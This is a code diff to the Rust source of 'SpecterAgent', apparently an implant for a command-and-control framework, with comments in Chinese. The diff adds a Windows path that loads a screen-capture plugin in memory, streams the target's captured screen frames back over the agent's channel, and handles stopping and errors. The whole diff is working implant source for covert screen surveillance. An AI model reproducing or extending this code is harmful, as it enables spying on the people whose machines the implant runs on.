@@ -1181,6 +1181,31 @@ impl SpecterAgent {
 
         // 优先尝试建立 UDP 并交给独立 OS 线程：不受主循环 HTTP checkin / shell / download 阻塞。
         // 若独立实时 KCP 通道已提前存在且端口一致，直接复用，避免重置 KCP 会话。
+        // U4 试点：仅当 memory_execute=1 且无 UDP 加速通道时，允许内联采集走
+        // screen-capture 插件；插件加载/初始化失败即报错，不静默回退原生。
+        #[cfg(windows)]
+        let plugin_capture = self.config.memory_execute == 1;
+        #[cfg(windows)]
+        if plugin_capture && self.screen_udp.is_none() {
+            if let Err(error) = crate::plugin::ensure_screen_capture_plugin() {
+                warn!(request_id, %error, "屏幕流插件加载失败");
+                return Err(error);
+            }
+            if let Err(error) = crate::plugin::screen_capture_init(
+                0,
+                max_height.unwrap_or(0),
+                u32::from(monitor_index),
+                fps,
+            ) {
+                warn!(request_id, %error, "屏幕流插件初始化失败");
+                return Err(error);
+            }
+            self.screen_stream = None;
+            self.screen_request_id = request_id;
+            self.screen_error_streak = 0;
+            info!(request_id, "屏幕流已启动（screen-capture 插件内联模式）");
+            return Ok(());
+        }
         let requested_port =
             super::screen_udp::parse_screen_endpoint(payload).map_or(0, |(_host, port)| port);
         let reusable = self
@@ -1290,6 +1315,13 @@ impl SpecterAgent {
 
     /// 丢弃推流管道或停止独立推流线程。DXGI/MF 对象随 `drop` 释放，不需要额外清理步骤。
     fn stop_screen_stream(&mut self) {
+        #[cfg(windows)]
+        if self.config.memory_execute == 1
+            && self.screen_stream.is_none()
+            && let Err(error) = crate::plugin::screen_capture_stop()
+        {
+            warn!(%error, "屏幕采集插件停止失败");
+        }
         if let Some(worker) = self.screen_worker.as_mut() {
             worker.suspend();
             info!(
@@ -1333,6 +1365,47 @@ impl SpecterAgent {
     /// 同一轮 `sleep_with_stream` 内所有帧复用同一个值，避免每帧读环境变量。
     /// 没有新画面时 `pump()` 返回空列表，这是正常情况，不计失败。
     pub(super) async fn pump_and_send_screen(&mut self, acquire_wait_ms: u32) -> bool {
+        #[cfg(windows)]
+        if self.config.memory_execute == 1
+            && self.screen_stream.is_none()
+            && self.screen_udp.is_none()
+        {
+            let plugin_result = crate::plugin::screen_capture_pump();
+            let (count, bytes) = match plugin_result {
+                Ok(value) => value,
+                Err(error) => {
+                    self.record_screen_failure(&format!("屏幕采集插件失败：{error}"));
+                    return false;
+                }
+            };
+            let mut offset = 0usize;
+            let mut emitted_any = false;
+            while offset < bytes.len() {
+                match red_cell_common::demon::ScreenFrame::decode(&bytes[offset..]) {
+                    Ok(frame) => {
+                        let consumed =
+                            red_cell_common::demon::SCREEN_FRAME_HEADER_LEN + frame.payload.len();
+                        offset += consumed;
+                        emitted_any = true;
+                        let payload = bytes[offset - consumed..offset].to_vec();
+                        if !self.send_screen_payload(&payload).await {
+                            self.record_screen_failure("屏幕帧发送失败");
+                            return emitted_any;
+                        }
+                    }
+                    Err(error) => {
+                        self.record_screen_failure(&format!("屏幕采集插件帧解码失败：{error}"));
+                        return emitted_any;
+                    }
+                }
+            }
+            if count as usize > 0 && !emitted_any {
+                self.record_screen_failure("屏幕采集插件返回帧数与实际字节不一致");
+                return false;
+            }
+            self.screen_error_streak = 0;
+            return emitted_any;
+        }
         // UDP 通道必须每一拍无条件推进：即使这一拍采集失败，NACK、保活包与
         // 对端的关键帧请求也要按时处理，否则对端会误判链路已断。
         let (keyframe_requested, send_failures) = match self.screen_udp.as_mut() {
